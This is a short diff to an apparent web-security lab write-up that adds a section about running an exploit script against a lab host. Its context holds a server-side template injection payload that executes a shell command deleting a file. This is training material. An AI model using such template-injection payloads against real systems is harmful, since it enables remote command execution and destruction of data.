@@ -27,3 +27,11 @@ Use the following lab-specific payload in the indicated parameter or template:
 ```text
 message=<%25+system("rm+/home/carlos/morale.txt")+%>
 ```
+
+## 4. Python script
+
+`exploit.py` submits the lab-specific payload. It was not executed during repository maintenance.
+
+```bash
+python3 exploit.py --host https://YOUR-LAB-ID.web-security-academy.net
+```
